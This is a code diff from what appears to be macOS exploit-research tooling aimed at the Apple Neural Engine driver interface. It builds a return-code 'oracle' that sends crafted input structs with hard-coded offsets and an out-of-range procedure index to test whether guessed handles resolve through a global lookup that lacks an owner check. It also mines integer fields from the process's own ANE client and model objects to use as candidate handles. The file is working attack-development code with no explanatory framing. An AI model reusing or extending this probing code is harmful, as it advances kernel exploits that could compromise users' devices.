@@ -27,6 +27,7 @@
 #include <fcntl.h>
 #include <mach/mach.h>
 #include <objc/message.h>
+#include <objc/runtime.h>
 #include <stdio.h>
 #include <string.h>
 #include <sys/sysctl.h>
@@ -79,7 +80,7 @@ static uint32_t p218_oracle_unmap_oob(uint32_t conn, uint64_t hb) {
     memcpy(sinb + 0xc08, &hb, 8);     // handle_b -> U+0x1890 (global lookup 0x8c62b90, verified no owner filter)
     uint32_t cnt = 0;                // sin+0xc10 record count -> 0 (memcpy size 0 at U+0xa0; pre-gate allows <0x81)
     memcpy(sinb + 0xc10, &cnt, 4);
-    uint32_t idx = 0x1000;           // sin+0xc14 -> U+0x189c index: OOB -> pure error return before any unmap
+    uint32_t idx = 0xffffffffu;      // sin+0xc14 = procedureId (note 329 verified): 0xffffffff invalid -> pure 0x2c2 on lookup hit, 0x2f0 on miss
     memcpy(sinb + 0xc14, &idx, 4);
     size_t osz = 0;
     int kr = p_call_s(conn, 6, sinb, sizeof(sinb), NULL, &osz);
@@ -131,6 +132,51 @@ static NSString *p218_session_hint(uint32_t conn, uint64_t h, uint8_t hintType) 
         hexs = ms;
     }
     return [NSString stringWithFormat:@"kr=0x%08x osz=%lu sout=%@", (unsigned)kr, (unsigned long)osz, hexs];
+}
+
+// Safe userspace integer-ivar harvest on OUR own loaded model/client objects (no pointer derefs on integers;
+// KVC @try/@catch for nested '@' objects). Maps decimal value string -> source label for non-0x2f0 attribution.
+static void p218_collect_int_ivars(id obj, NSString *tag, NSMutableDictionary<NSString *, NSString *> *valToLabel,
+                                   NSMutableSet<NSNumber *> *seen, int depth) {
+    if (!obj || depth > 2 || valToLabel.count >= 500) return;
+    NSNumber *ak = @((uintptr_t)obj);
+    if ([seen containsObject:ak]) return;
+    [seen addObject:ak];
+
+    Class cls = object_getClass(obj);
+    while (cls) {
+        unsigned int n = 0;
+        Ivar *ivs = class_copyIvarList(cls, &n);
+        for (unsigned i = 0; i < n; i++) {
+            const char *enc = ivar_getTypeEncoding(ivs[i]);
+            const char *nm = ivar_getName(ivs[i]);
+            ptrdiff_t off = ivar_getOffset(ivs[i]);
+            if (!enc || !nm || off <= 0 || off > 0x4000) continue;
+            char c = enc[0];
+            if (c == 'q' || c == 'Q' || c == 'l' || c == 'L' || c == 'i' || c == 'I') {
+                uint64_t v = 0;
+                if (c == 'i') { int32_t sv = *(int32_t *)((char *)(__bridge void *)obj + off); if (sv <= 0) continue; v = (uint64_t)sv; }
+                else if (c == 'I') { v = (uint64_t)(*(uint32_t *)((char *)(__bridge void *)obj + off)); }
+                else if (c == 'q' || c == 'l') { long long sv = *(long long *)((char *)(__bridge void *)obj + off); if (sv <= 0) continue; v = (uint64_t)sv; }
+                else { v = *(uint64_t *)((char *)(__bridge void *)obj + off); }
+                if (v < 4 || v >= 0x100000000000ULL) continue;   // skip tiny flags (1..3) and >16TB values
+                NSString *vk = [NSString stringWithFormat:@"%llu", (unsigned long long)v];
+                if (!valToLabel[vk]) {
+                    valToLabel[vk] = [NSString stringWithFormat:@"%s@%@(0x%tx)", nm, tag, off];
+                }
+            } else if (c == '@' && depth < 2) {
+                NSString *kn = [NSString stringWithUTF8String:nm];
+                id sub = nil;
+                @try { sub = [obj valueForKey:kn]; } @catch (__unused NSException *e) { sub = nil; }
+                if (sub && [sub isKindOfClass:[NSObject class]]) {
+                    NSString *ntag = [NSString stringWithFormat:@"%@.%@", tag, kn];
+                    p218_collect_int_ivars(sub, ntag, valToLabel, seen, depth + 1);
+                }
+            }
+        }
+        free(ivs);
+        cls = class_getSuperclass(cls);
+    }
 }
 
 @implementation P218AneCrossHandle
@@ -358,9 +404,27 @@ static NSString *p218_session_hint(uint32_t conn, uint64_t h, uint8_t hintType) 
     for (NSNumber *n in harvest) if (n.unsignedLongLongValue) [candSet addObject:n];
     NSMutableArray<NSNumber *> *ordered = [NSMutableArray arrayWithArray:@[@0ULL, @1ULL, @0xdeadbeefULL, @0xdeadbeefcafebabeULL]];
     for (NSNumber *n in candSet) if (![ordered containsObject:n]) [ordered addObject:n];
-    if (ordered.count > 64) [ordered removeObjectsInRange:NSMakeRange(64, ordered.count - 64)];
 
-    p218_log(@"Running UnMap lookup oracle on %lu candidate handle_b values (index=0x1000 OOB -> no unmap possible)...", (unsigned long)ordered.count);
+    // v3: self-discover integer handles inside our own loaded _ANEModel / _ANEInMemoryModel / _ANEClient objects
+    NSMutableDictionary<NSString *, NSString *> *valToLabel = [NSMutableDictionary dictionary];
+    NSMutableSet<NSNumber *> *seenObj = [NSMutableSet set];
+    p218_collect_int_ivars(client, @"_ANEClient", valToLabel, seenObj, 0);
+    for (NSArray *pair in clientModels) {
+        if (pair.count) p218_collect_int_ivars(pair[0], @"ANEModel", valToLabel, seenObj, 0);
+    }
+    for (id m in inMemModels) p218_collect_int_ivars(m, @"InMemModel", valToLabel, seenObj, 0);
+    p218_log(@"Self-discovered %lu candidate integer values from model/client ivars (testing in side-effect-free sel6 oracle)", (unsigned long)valToLabel.count);
+    NSUInteger addedIvar = 0;
+    for (NSString *vk in valToLabel) {
+        if (ordered.count >= 320) break;
+        uint64_t v = strtoull(vk.UTF8String, NULL, 10);
+        NSNumber *nn = @(v);
+        if (![ordered containsObject:nn]) { [ordered addObject:nn]; addedIvar++; }
+    }
+    p218_log(@"Added %lu new ivar candidates into sel6 matrix (total %lu candidates; procedureId=0xffffffff, N=0).",
+             (unsigned long)addedIvar, (unsigned long)ordered.count);
+
+    p218_log(@"Running UnMap lookup oracle on %lu candidate handle_b values (N=0, procedureId=0xffffffff -> pure 0x2f0 vs 0x2c2 oracle)...", (unsigned long)ordered.count);
     int hitA = 0, hitB = 0, hitT4 = 0;
     for (NSUInteger i = 0; i < ordered.count; i++) {
         uint64_t hb = ordered[i].unsignedLongLongValue;
@@ -371,11 +435,14 @@ static NSString *p218_session_hint(uint32_t conn, uint64_t h, uint8_t hintType) 
         if (m1) hitA++;
         if (m2) hitB++;
         if (m4) hitT4++;
-        p218_log(@"  hb=0x%016llx -> A(t1) kr=0x%08x%s | B(t1) kr=0x%08x%s | C(t4) kr=0x%08x%s",
+        NSString *vk = [NSString stringWithFormat:@"%llu", (unsigned long long)hb];
+        NSString *lbl = valToLabel[vk];
+        p218_log(@"  hb=0x%016llx -> A(t1) kr=0x%08x%s | B(t1) kr=0x%08x%s | C(t4) kr=0x%08x%s%@",
                  (unsigned long long)hb,
                  (unsigned)kr1, m1 ? " [NON-2f0]" : "",
                  (unsigned)kr2, m2 ? " [NON-2f0]" : "",
-                 (unsigned)kr4, m4 ? " [NON-2f0]" : "");
+                 (unsigned)kr4, m4 ? " [NON-2f0]" : "",
+                 lbl ? [NSString stringWithFormat:@" <src: %@>", lbl] : @"");
     }
     p218_log(@"ORACLE SUMMARY: non-0x2f0 (lookup-resolved past global lookup) counts: A(t1)=%d B(t1)=%d C(t4)=%d out of %lu candidates.",
              hitA, hitB, hitT4, (unsigned long)ordered.count);
